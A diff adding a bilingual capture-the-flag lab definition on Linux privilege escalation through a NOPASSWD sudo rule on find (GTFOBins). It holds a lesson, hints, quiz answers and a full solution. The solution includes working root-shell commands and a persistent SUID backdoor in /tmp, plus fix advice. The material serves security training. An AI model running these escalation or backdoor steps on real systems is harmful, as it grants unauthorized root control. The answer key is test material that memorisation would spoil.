@@ -1,0 +1,229 @@
+id: pe04-gtfobins
+path: privesc
+area: privesc
+level: medio
+score: 5
+order: 4
+tags: [privesc, sudo, gtfobins, misconfiguration]
+guides: [linux-base, privesc-linux, report]
+cwes: [250, 269]
+title: {it: "PE04 · Da utente a root: una regola sudo e GTFOBins", en: "PE04 · From user to root: one sudo rule and GTFOBins"}
+summary:
+  it: "Hai un permesso sudo NOPASSWD su un solo binario. Sembra innocuo, ma quel binario sa eseguire altri comandi: con una tecnica GTFOBins lo trasformi in una shell di root."
+  en: "You have a NOPASSWD sudo permission on a single binary. It looks harmless, but that binary can run other commands: with a GTFOBins technique you turn it into a root shell."
+lesson:
+  it: |
+    ## L'idea: a volte basta un solo permesso sudo
+    Hai una shell da utente normale. Il primo passo della checklist di privilege escalation è chiedersi
+    **cosa puoi eseguire con privilegi più alti**. Il comando chiave è:
+    ```
+    sudo -l
+    ```
+    che elenca i comandi che puoi lanciare con `sudo`, **come quale utente** (spesso root) e se serve o no
+    la password (`NOPASSWD`).
+
+    ## Il difetto: il binario sa eseguire altri comandi
+    Concedere `sudo` su un singolo programma sembra prudente, ma molti comandi "normali" sanno **eseguire
+    altri comandi** o aprire una shell. Se puoi lanciarne uno **come root**, quella capacità diventa una
+    **shell di root**. Esempi classici: `find`, `vim`, `less`, `awk`, `tar`, `env`, `python`.
+
+    ## GTFOBins
+    **GTFOBins** (https://gtfobins.github.io) è la knowledge base che raccoglie, **binario per binario**, i
+    modi per "evadere" verso una shell o leggere/scrivere file con privilegi elevati, con le voci specifiche
+    per l'uso tramite **sudo**. È la prima risorsa da consultare quando trovi un permesso sudo sospetto.
+
+    ## Il caso di questo lab: find
+    `find` non serve solo a cercare file: con l'opzione `-exec` **esegue un comando** per ogni risultato.
+    Lanciato via `sudo` (quindi come root), il comando in `-exec` gira **come root**:
+    ```
+    sudo find . -maxdepth 0 -exec /bin/sh -c 'id; cat /root/root.txt' \;
+    ```
+    `-maxdepth 0` fa agire `find` solo sul punto di partenza (`.`), così `-exec` scatta **una volta sola**:
+    l'attacco è pulito, deterministico e non interattivo. Qui `sudo` esegue `find` direttamente come root,
+    quindi non c'è il tipico problema dei binari SUID che abbassano i privilegi: la shell parte già a uid 0.
+
+    La guida *Privilege escalation Linux* ha la checklist completa: `sudo -l` è tra le primissime voci.
+  en: |
+    ## The idea: sometimes a single sudo permission is enough
+    You have a normal user shell. The first step of the privilege-escalation checklist is to ask **what you
+    can run with higher privileges**. The key command is:
+    ```
+    sudo -l
+    ```
+    which lists the commands you may run with `sudo`, **as which user** (often root) and whether a password
+    is required (`NOPASSWD`).
+
+    ## The flaw: the binary can run other commands
+    Granting `sudo` on a single program looks cautious, but many "normal" commands can **run other commands**
+    or open a shell. If you can launch one **as root**, that ability becomes a **root shell**. Classic
+    examples: `find`, `vim`, `less`, `awk`, `tar`, `env`, `python`.
+
+    ## GTFOBins
+    **GTFOBins** (https://gtfobins.github.io) is the knowledge base that collects, **binary by binary**, the
+    ways to "break out" to a shell or read/write files with elevated privileges, with entries specific to use
+    through **sudo**. It is the first resource to check when you find a suspicious sudo permission.
+
+    ## This lab's case: find
+    `find` is not only for searching files: with the `-exec` option it **runs a command** for every match.
+    Launched through `sudo` (that is, as root), the command in `-exec` runs **as root**:
+    ```
+    sudo find . -maxdepth 0 -exec /bin/sh -c 'id; cat /root/root.txt' \;
+    ```
+    `-maxdepth 0` makes `find` act only on the starting point (`.`), so `-exec` fires **exactly once**: the
+    attack is clean, deterministic and non-interactive. Here `sudo` runs `find` directly as root, so there is
+    none of the usual SUID privilege-drop pitfall: the shell starts already at uid 0.
+
+    The *Linux privilege escalation* guide has the full checklist: `sudo -l` is one of the very first items.
+briefing:
+  it: |
+    Hai un accesso SSH di basso livello sul server di archiviazione documentale della *Ditta Morandi*,
+    **10.66.34.10**, con le credenziali **utente / utente**.
+
+    Obiettivi:
+    1. leggi la flag dell'utente (`/home/utente/user.txt`);
+    2. all'utente è stato concesso un permesso `sudo` su un singolo comando: sfruttalo per **diventare root**;
+    3. leggi la flag finale (`/root/root.txt`) e annota **quale binario** hai sfruttato e **come si chiama**
+       la knowledge base che documenta queste evasioni.
+  en: |
+    You have a low-level SSH access on *Ditta Morandi*'s document archive server, **10.66.34.10**, with the
+    credentials **utente / utente**.
+
+    Goals:
+    1. read the user flag (`/home/utente/user.txt`);
+    2. the user has been granted a `sudo` permission on a single command: abuse it to **become root**;
+    3. read the final flag (`/root/root.txt`) and note **which binary** you abused and **what the knowledge
+       base** that documents these escapes is called.
+networks:
+  - {name: lan, subnet: 10.66.34.0/24, attacker: true}
+hosts:
+  - {name: box, build: box, hostname: box, ips: {lan: 10.66.34.10}, mem_mb: 64, cpus: 0.5}
+flags:
+  - {id: user, title: {it: "Accesso iniziale", en: "Initial access"}, points: 10, host: box, path: /home/utente/user.txt, owner: "utente:utente", mode: "0600"}
+  - {id: root, title: {it: "Root", en: "Root"}, points: 30, host: box, path: /root/root.txt, owner: "root:root", mode: "0600"}
+questions:
+  - {id: enumera, points: 5, prompt: {it: "Quale comando elenca i permessi sudo del tuo utente?", en: "Which command lists your user's sudo permissions?"}, answers: ["sudo -l", "re:sudo ?-l"]}
+  - {id: binario, points: 5, prompt: {it: "Su quale binario hai un permesso sudo NOPASSWD che puoi sfruttare?", en: "On which binary do you have a NOPASSWD sudo permission you can abuse?"}, answers: ["find", "/usr/bin/find", "re:find"]}
+  - {id: gtfobins, points: 10, prompt: {it: "Come si chiama la knowledge base che elenca, binario per binario, come evadere verso una shell?", en: "What is the knowledge base that lists, binary by binary, how to break out to a shell called?"}, answers: ["GTFOBins", "gtfobins", "re:[Gg][Tt][Ff][Oo][Bb][Ii][Nn][Ss]"]}
+hints:
+  - {cost: 3, text: {it: "Dopo l'accesso, il primo comando della checklist privesc è `sudo -l`: elenca cosa puoi eseguire e come quale utente. Guarda la voce NOPASSWD.", en: "After login, the first command of the privesc checklist is `sudo -l`: it lists what you can run and as which user. Look at the NOPASSWD entry."}}
+  - {cost: 5, text: {it: "Puoi eseguire `/usr/bin/find` come root senza password. `find` non serve solo a cercare: con `-exec` lancia altri comandi, che erediteranno i privilegi di root.", en: "You can run `/usr/bin/find` as root without a password. `find` is not just for searching: with `-exec` it launches other commands, which will inherit root's privileges."}}
+  - {cost: 8, text: {it: "Cerca `find` su GTFOBins (voce *sudo*). L'evasione pulita e non interattiva è: `sudo /usr/bin/find . -maxdepth 0 -exec /bin/sh -c 'id; cat /root/root.txt' \\;`", en: "Look up `find` on GTFOBins (the *sudo* entry). The clean, non-interactive escape is: `sudo /usr/bin/find . -maxdepth 0 -exec /bin/sh -c 'id; cat /root/root.txt' \\;`"}}
+solution:
+  it: |
+    ## 1. Accesso iniziale
+    Dal terminale attaccante:
+    ```
+    ssh utente@10.66.34.10          # password: utente
+    cat ~/user.txt
+    cat ~/LEGGIMI.txt               # accenna all'uso di find con sudo per l'inventario
+    id                              # utente normale, nessun gruppo speciale
+    ```
+
+    ## 2. Enumera i permessi sudo
+    Il primo controllo della checklist privesc:
+    ```
+    sudo -l
+    ```
+    Risultato:
+    ```
+    User utente may run the following commands:
+        (root) NOPASSWD: /usr/bin/find
+    ```
+    Puoi eseguire `/usr/bin/find` **come root** e **senza password**.
+
+    ## 3. Perché find porta a root (GTFOBins)
+    `find` non serve solo a cercare: con `-exec` **esegue un comando** per ogni risultato. Lanciato via sudo,
+    quel comando gira **come root**. La knowledge base **GTFOBins**
+    (https://gtfobins.github.io/gtfobins/find/) documenta esattamente questa evasione alla voce *find → sudo*.
+
+    ## 4. Evasione e lettura della flag di root
+    Versione pulita, non interattiva (legge direttamente la flag):
+    ```
+    sudo /usr/bin/find . -maxdepth 0 -exec /bin/sh -c 'id; cat /root/root.txt' \;
+    # uid=0(root) gid=0(root) ...  -> la flag di root viene stampata subito dopo
+    ```
+    `-maxdepth 0` fa agire find solo su `.`, quindi `-exec` scatta una sola volta: deterministico.
+
+    In alternativa, una **shell di root interattiva**:
+    ```
+    sudo /usr/bin/find . -maxdepth 0 -exec /bin/sh \;
+    id                              # uid=0(root)
+    cat /root/root.txt
+    ```
+    Oppure, per una **shell SUID persistente** (facoltativo):
+    ```
+    sudo /usr/bin/find . -maxdepth 0 -exec /bin/sh -c 'cp /bin/bash /tmp/rootbash; chmod 4755 /tmp/rootbash' \;
+    /tmp/rootbash -p                # euid=0
+    id
+    cat /root/root.txt
+    ```
+    (`-p` evita che bash abbassi i privilegi.)
+
+    ## Perché succede e come si corregge
+    - **sudo NOPASSWD su un binario che esegue comandi** (CWE-250 *esecuzione con privilegi non necessari*,
+      CWE-269 *gestione impropria dei privilegi*): dare `sudo` su `find` (o `vim`, `less`, `awk`, `tar`, `env`,
+      `python`…) equivale a concedere una shell di root. L'elenco completo è su GTFOBins.
+    - **Rimedi**, dal più debole al più solido:
+      1. togliere `NOPASSWD` impone almeno la password, ma `find` resta sfruttabile anche con password;
+      2. restringere agli argomenti sicuri nel sudoers è fragile: `-exec` rende `find` difficile da confinare;
+      3. **eliminare del tutto il diritto** (`rm /etc/sudoers.d/utente`). Se serve davvero inventariare i file,
+         usare uno strumento mirato che non possa eseguire comandi, o uno script fisso con argomenti bloccati.
+  en: |
+    ## 1. Initial access
+    From the attacker terminal:
+    ```
+    ssh utente@10.66.34.10          # password: utente
+    cat ~/user.txt
+    cat ~/LEGGIMI.txt               # mentions using find with sudo for the inventory
+    id                              # a normal user, no special groups
+    ```
+
+    ## 2. Enumerate sudo permissions
+    The first check of the privesc checklist:
+    ```
+    sudo -l
+    ```
+    Result:
+    ```
+    User utente may run the following commands:
+        (root) NOPASSWD: /usr/bin/find
+    ```
+    You can run `/usr/bin/find` **as root** and **without a password**.
+
+    ## 3. Why find leads to root (GTFOBins)
+    `find` is not only for searching: with `-exec` it **runs a command** for every match. Launched through
+    sudo, that command runs **as root**. The knowledge base **GTFOBins**
+    (https://gtfobins.github.io/gtfobins/find/) documents exactly this escape under the *find → sudo* entry.
+
+    ## 4. Escape and read the root flag
+    Clean, non-interactive version (reads the flag directly):
+    ```
+    sudo /usr/bin/find . -maxdepth 0 -exec /bin/sh -c 'id; cat /root/root.txt' \;
+    # uid=0(root) gid=0(root) ...  -> the root flag is printed right after
+    ```
+    `-maxdepth 0` makes find act only on `.`, so `-exec` fires exactly once: deterministic.
+
+    Alternatively, an **interactive root shell**:
+    ```
+    sudo /usr/bin/find . -maxdepth 0 -exec /bin/sh \;
+    id                              # uid=0(root)
+    cat /root/root.txt
+    ```
+    Or, for a **persistent SUID shell** (optional):
+    ```
+    sudo /usr/bin/find . -maxdepth 0 -exec /bin/sh -c 'cp /bin/bash /tmp/rootbash; chmod 4755 /tmp/rootbash' \;
+    /tmp/rootbash -p                # euid=0
+    id
+    cat /root/root.txt
+    ```
+    (`-p` keeps bash from dropping privileges.)
+
+    ## Why it happens and how to fix it
+    - **sudo NOPASSWD on a binary that runs commands** (CWE-250 *execution with unnecessary privileges*,
+      CWE-269 *improper privilege management*): granting `sudo` on `find` (or `vim`, `less`, `awk`, `tar`,
+      `env`, `python`…) is the same as granting a root shell. The full list is on GTFOBins.
+    - **Fixes**, from weakest to strongest:
+      1. removing `NOPASSWD` at least forces the password, but `find` stays exploitable even with a password;
+      2. restricting to safe arguments in sudoers is fragile: `-exec` makes `find` hard to confine;
+      3. **drop the right entirely** (`rm /etc/sudoers.d/utente`). If file inventory is really needed, use a
+         dedicated tool that cannot run commands, or a fixed script with locked-down arguments.
